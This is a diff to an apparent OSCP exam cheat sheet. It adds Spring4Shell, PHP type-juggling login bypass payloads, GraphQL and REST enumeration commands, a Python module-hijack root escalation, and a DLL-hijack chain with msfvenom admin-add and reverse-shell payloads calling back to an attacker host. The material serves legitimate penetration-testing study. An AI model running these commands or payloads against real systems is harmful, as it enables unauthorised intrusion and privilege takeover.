@@ -3216,6 +3216,7 @@ nmap -p&lt;port&gt; --script &quot;default,safe,version&quot; $IP
 <tr><td><strong>OpenSSL 1.0.1–1.0.1f</strong></td><td>CVE-2014-0160 <strong>Heartbleed</strong></td><td>memory leak (creds/keys)</td><td><code>nmap --script ssl-heartbleed</code> ; <code>searchsploit heartbleed</code></td></tr>
 <tr><td><strong>Drupal &lt;7.58 / &lt;8.5.1</strong></td><td>CVE-2018-7600 <strong>Drupalgeddon2</strong></td><td><strong>unauth RCE</strong></td><td>github <strong>dreadlocked/Drupalgeddon2</strong> ; <code>searchsploit drupal</code></td></tr>
 <tr><td><strong>log4j 2.0-beta9 – 2.14.1</strong></td><td>CVE-2021-44228 <strong>Log4Shell</strong></td><td><strong>unauth RCE</strong> (JNDI)</td><td>github <strong>kozmer/log4j-shell-poc</strong> ; inject <code>${jndi:ldap://KALI/x}</code> into any logged field</td></tr>
+<tr><td><strong>Spring (Core) on JDK9+, Tomcat WAR</strong></td><td>CVE-2022-22965 <strong>Spring4Shell</strong></td><td><strong>unauth RCE</strong></td><td><code>searchsploit spring4shell</code> / github <strong>reznok/Spring4Shell-POC</strong> — POST crafted <code>class.module.classLoader...</code> params to drop a JSP webshell</td></tr>
 <tr><td><strong>PHP-CGI &lt;5.3.12/&lt;5.4.2</strong></td><td>CVE-2012-1823</td><td><strong>RCE</strong> (query-string arg inject)</td><td>MSF <code>exploit/multi/http/php_cgi_arg_injection</code></td></tr>
 <tr><td><strong>phpMyAdmin 4.8.0–4.8.1</strong></td><td>CVE-2018-12613</td><td>LFI → RCE</td><td><code>searchsploit phpmyadmin</code> → EDB-<strong>44928</strong></td></tr>
 <tr><td><strong>Grav CMS ≤ 1.10.7</strong> (admin)</td><td>CVE-2021-21425</td><td><strong>unauth RCE</strong> (YAML scheduler)</td><td>EDB-<strong>49973</strong> (<code>-u http://.../grav-admin/</code>). Box: Astronaut</td></tr>
@@ -3459,7 +3460,31 @@ python3 jwt_tool.py &lt;JWT&gt; -T           # interactive tamper/forge tool   [
 <p><strong>Common attacks:</strong> <code>alg:none</code> (drop the signature), weak HMAC secret (crack + re-sign), <code>kid</code>/<code>jku</code> injection, RS256→HS256 confusion (sign with the public key as the HMAC secret).</p>
 <p><strong>Where it leads:</strong> forged admin token → privileged access.</p>
 <h2 id="v4-[web-authbypass]-ways-to-get-past-a-login">[WEB-AUTHBYPASS]  ways to get past a login<a class="anchor" href="#v4-[web-authbypass]-ways-to-get-past-a-login">#</a></h2>
-<p>SQLi auth bypass (<code class="tag">[SQLI]</code>) · default/weak creds · password-reset token flaws · &quot;forced browsing&quot; straight to an authenticated page · cookie/<code>role</code> tampering · JWT forging (<code class="tag">[WEB-JWT]</code>) · HTTP verb tampering · 403-bypass tricks (<code class="tag">[WEB-403-BYPASS]</code>) · 2FA bypass.</p>
+<p>SQLi auth bypass (<code class="tag">[SQLI]</code>) · default/weak creds · password-reset token flaws · &quot;forced browsing&quot; straight to an authenticated page · cookie/<code>role</code> tampering · JWT forging (<code class="tag">[WEB-JWT]</code>) · HTTP verb tampering · 403-bypass tricks (<code class="tag">[WEB-403-BYPASS]</code>) · 2FA bypass · <strong>PHP type juggling</strong> (below).</p>
+<h3 id="v4-[web-type-juggling]-php-loose-comparison-auth-bypass-a-classic-oscp-web-trick">[WEB-TYPE-JUGGLING]  PHP loose comparison (<code>==</code>) auth bypass  — a classic OSCP web trick<a class="anchor" href="#v4-[web-type-juggling]-php-loose-comparison-auth-bypass-a-classic-oscp-web-trick">#</a></h3>
+<p>PHP&#x27;s <code>==</code> compares *loosely*: it converts types before comparing, which breaks naive auth checks. You get the source (via LFI/<code>.git</code>/backup) and see code like <code>if ($_POST[&#x27;pass&#x27;] == $stored)</code> or <code>if (strcmp($_POST[&#x27;pass&#x27;],$stored)==0)</code> or <code>if (md5($pass)==$known)</code>. Abuse it:</p>
+<pre><code># 1) MAGIC HASHES — two different strings whose md5/sha1 both start with &quot;0e...&quot; are treated as 0==0 (true).
+#    If the check is  md5($input) == $hash  and $hash is a &quot;0e&quot; magic hash, send a value whose md5 is also 0e...:
+#      md5(&quot;240610708&quot;) = 0e462097431906509019562988736854   → compares equal to ANY other 0e... hash
+#      send pass=240610708  (or &#x27;QNKCDZO&#x27;, or sha1 magic: &#x27;aaroZmOk&#x27;)
+# 2) strcmp() BYPASS — strcmp(array, string) returns NULL in old PHP; NULL==0 is true:
+#      send the param as an ARRAY:   password[]=x     (i.e. pass[]= in the POST body / ?password[]=x)
+#      → strcmp([&quot;x&quot;], &quot;secret&quot;)==0  evaluates true → logged in
+# 3) JSON &quot;type confusion&quot; — if the app does  json_decode(...) and compares  ==  :
+#      send  {&quot;password&quot;: true}  or  {&quot;password&quot;: 0}  to match loosely
+# 4) == vs ===  — only &#x27;==&#x27; is vulnerable; &#x27;===&#x27; (strict) is safe. The bug is ALWAYS in the source — read it first.</code></pre>
+<blockquote><strong>How you&#x27;d spot it:</strong> you can read the PHP source and the login uses <code>==</code>, <code>strcmp</code>, or a hash compare with a <code>0e...</code> value. No source = you can still *try* <code>password[]=</code> blindly against a PHP login.</blockquote>
+<h3 id="v4-[web-api-graphql]-rest-api-graphql-enumeration">[WEB-API-GRAPHQL]  REST API &amp; GraphQL enumeration<a class="anchor" href="#v4-[web-api-graphql]-rest-api-graphql-enumeration">#</a></h3>
+<p>Modern apps expose an API — enumerate it like any other surface:</p>
+<pre><code># REST: look for the docs/spec, then read every endpoint + method:
+feroxbuster -u http://{T} -w /usr/share/seclists/Discovery/Web-Content/api/api-endpoints.txt
+curl -s http://{T}/swagger.json ; curl -s http://{T}/openapi.json ; curl -s http://{T}/api/swagger-ui/   # auto-generated docs = free endpoint map
+curl -s http://{T}/api/ ; curl -s http://{T}/v1/ ; curl -s http://{T}/api/v2/users   # try versions; look for IDOR [WEB-IDOR]
+# GraphQL (usually /graphql or /api/graphql): INTROSPECTION dumps the whole schema:
+curl -s http://{T}/graphql -H &#x27;Content-Type: application/json&#x27; -d &#x27;{&quot;query&quot;:&quot;{__schema{types{name fields{name}}}}&quot;}&#x27;
+#   → read the schema → query sensitive fields (users, passwords, tokens); try mutations for auth bypass/registration
+#   tools: graphw00f (fingerprint), graphql-voyager/InQL (map). If introspection is off, brute field names.</code></pre>
+<p><strong>Leads to:</strong> leaked endpoints → IDOR/broken-auth/injection; GraphQL schema → sensitive queries/mutations. <code class="tag">[WEB-IDOR]</code>, <code class="tag">[WEB-AUTHBYPASS]</code>.</p>
 <h2 id="v4-[web-xss]-cross-site-scripting-rarely-the-oscp-path-just-recognise-it">[WEB-XSS]  Cross-Site Scripting  (rarely the OSCP path — just recognise it)<a class="anchor" href="#v4-[web-xss]-cross-site-scripting-rarely-the-oscp-path-just-recognise-it">#</a></h2>
 <p>Reflected/stored/DOM XSS runs your JavaScript in a victim&#x27;s browser. <strong>Low value on OSCP</strong> because there&#x27;s usually no real victim to attack — unless the box simulates an admin who visits pages. Test with <code>&lt;script&gt;alert(1)&lt;/script&gt;</code>; only useful for session theft/CSRF when a victim exists.</p>
 <h2 id="v4-[common-rabbit-holes-web]-where-beginners-waste-hours">[COMMON-RABBIT-HOLES web]  — where beginners waste hours<a class="anchor" href="#v4-[common-rabbit-holes-web]-where-beginners-waste-hours">#</a></h2>
@@ -4000,6 +4025,18 @@ gdb -nx -ex &#x27;python import os; os.setuid(0)&#x27; -ex &#x27;!sh&#x27; -ex q
 <p><strong>Detect:</strong> a SUID/cron/sudo program calls another command by name (find out via <code>strings</code> / <code>ltrace -f ./bin</code>).</p>
 <p><strong>Exploit:</strong> <code>echo &#x27;/bin/bash -p&#x27; &gt; /tmp/service; chmod +x /tmp/service; export PATH=/tmp:$PATH</code>, then trigger the parent program.</p>
 <p><strong>Verify:</strong> the parent runs your fake as root.</p>
+<h3 id="v6-[linux-python-hijack]-python-library-module-hijack-the-path-trick-for-python">[LINUX-PYTHON-HIJACK]  Python library / module hijack (the PATH trick for python)<a class="anchor" href="#v6-[linux-python-hijack]-python-library-module-hijack-the-path-trick-for-python">#</a></h3>
+<p><strong>What it is:</strong> a root cron/sudo/SUID-ish job runs a <strong>python script</strong>, and python imports modules from the <strong>script&#x27;s own directory first</strong>, then from writable <code>site-packages</code>, then <code>$PYTHONPATH</code>. If any of those is writable, drop a malicious module with the <strong>same name</strong> as something the script imports → your code runs as root on the next run.</p>
+<p><strong>Detect:</strong> a root-run <code>*.py</code> (seen via <code>pspy</code>, cron, or <code>sudo -l</code>). Check where it imports from and what&#x27;s writable:</p>
+<pre><code>ls -la &lt;dir-of-the-script&gt;                      # can you write a .py next to it?
+python3 -c &#x27;import sys; print(sys.path)&#x27;        # the import search order
+find / -writable -name &#x27;*.py&#x27; 2&gt;/dev/null ; find / -perm -o+w -type d 2&gt;/dev/null | grep -i python</code></pre>
+<p><strong>Exploit:</strong> say the root script does <code>import requests</code> (or any module) and its folder / a <code>site-packages</code> dir is writable:</p>
+<pre><code># create a file named exactly like the imported module, earlier in sys.path:
+echo &#x27;import os; os.system(&quot;cp /bin/bash /tmp/rb; chmod +s /tmp/rb&quot;)&#x27; &gt; &lt;writable-path&gt;/requests.py
+# wait for the root job → /tmp/rb -p   (euid=0)</code></pre>
+<p>Also check **<code>$PYTHONPATH</code> in <code>sudo -l</code> env_keep** (like LD_PRELOAD but for python): <code>sudo PYTHONPATH=/tmp &lt;allowed-python-cmd&gt;</code>.</p>
+<p><strong>Verify:</strong> your module runs as root. <strong>Related:</strong> same idea as <code class="tag">[LINUX-PATH]</code> and <code class="tag">[LINUX-LD-LIBRARY]</code>.</p>
 <h2 id="v6-[linux-wildcard]-wildcard-injection">[LINUX-WILDCARD]  wildcard injection<a class="anchor" href="#v6-[linux-wildcard]-wildcard-injection">#</a></h2>
 <p>A cron/script runs <code>tar czf backup.tar.gz *</code> (or <code>chown *</code>, <code>rsync *</code>) in a folder you can write to. Because <code>*</code> expands to the filenames, you plant files whose names are actually command-line options:</p>
 <pre><code>cd &lt;dir&gt;
@@ -4126,9 +4163,19 @@ cmdkey /list &amp; dir C:\ &amp; net user
 <li><strong>Unquoted service path:</strong> <code>wmic service get name,pathname,startmode | findstr /i &quot;auto&quot; | findstr /i /v &quot;c:\windows\\&quot;</code> → a path with spaces, no quotes, and a writable folder along the way. <strong>Exploit:</strong> place <code>C:\Program.exe</code> (in the writable segment) → restart the service → it runs as the service account.</li>
 <li><strong>Writable service binary:</strong> <code>sc qc &lt;svc&gt;</code>; if you can overwrite the EXE → replace it with your payload → restart. <code>sc config &lt;svc&gt; binPath= &quot;C:\temp\rev.exe&quot;</code> (if you can change config) then <code>sc start &lt;svc&gt;</code>.</li>
 <li><strong>Weak service config permissions:</strong> <code>sc config &lt;svc&gt; binPath= &quot;cmd /c net localgroup administrators &lt;you&gt; /add&quot;</code> → <code>sc stop/start</code>.</li>
-<li><strong>DLL hijacking:</strong> a service loads a missing DLL from a writable folder → drop a malicious DLL <code class="tag">[LOOK-UP]</code>.</li>
+<li><strong>DLL hijacking:</strong> a service (or privileged app) tries to load a DLL that is <strong>missing</strong> or sits in a <strong>writable</strong> folder earlier in the search order → your DLL runs as the service account. Full chain:</li>
 </ul>
-<p><strong>Verify:</strong> a new admin / SYSTEM shell after the restart. <strong>Troubleshoot:</strong> you need restart rights (<code>sc start</code> denied → does it auto-restart, or can you <code>shutdown /r</code>?); <code>binPath=</code> needs a space after the <code>=</code>.</p>
+<p>  <code></code>`</p>
+<p>  1) FIND the missing/hijackable DLL — watch what the service loads with Procmon (filter: Result = &quot;NAME NOT FOUND&quot;,</p>
+<p>     Path ends &quot;.dll&quot;) on a lab copy; or PowerUp:  Find-ProcessDLLHijack / Find-PathDLLHijack</p>
+<p>     (writable dir on the system PATH = any app loading a bare-name DLL is hijackable).</p>
+<p>  2) BUILD the DLL (payload in DllMain, e.g. add an admin or run a reverse shell):</p>
+<p>     msfvenom -p windows/x64/exec CMD=&quot;net localgroup administrators &lt;you&gt; /add&quot; -f dll -o hijack.dll</p>
+<p>     (or -p windows/x64/shell_reverse_tcp LHOST=&lt;KALI&gt; LPORT=443 -f dll)</p>
+<p>  3) DROP it as the exact name in the writable folder the service checks first, then restart the service (or reboot).</p>
+<p>  <code></code>`</p>
+<p>  <strong>DLL proxying</strong> (when the app NEEDS the DLL&#x27;s real exports to keep working): build a DLL that forwards all exports to the real one AND runs your payload — so the app doesn&#x27;t crash. Generate with <code>SharpDllProxy</code> / <code>DLLSideLoader</code>, or <code>#pragma comment(linker, &quot;/export:...&quot;)</code> forwarders. Use this when a plain hijack breaks the program.</p>
+<p><strong>Verify:</strong> a new admin / SYSTEM shell after the restart. <strong>Troubleshoot:</strong> you need restart rights (<code>sc start</code> denied → does it auto-restart, or can you <code>shutdown /r</code>?); <code>binPath=</code> needs a space after the <code>=</code>; match the DLL architecture (x64 vs x86) to the target process.</p>
 <h2 id="v6-[windows-registry]-registry-based">[WINDOWS-REGISTRY]  registry-based<a class="anchor" href="#v6-[windows-registry]-registry-based">#</a></h2>
 <ul>
 <li><strong>AlwaysInstallElevated:</strong> if both <code>HKLM</code> and <code>HKCU</code> have <code>...\Installer\AlwaysInstallElevated = 1</code>, any <code>.msi</code> you install runs as SYSTEM.</li>
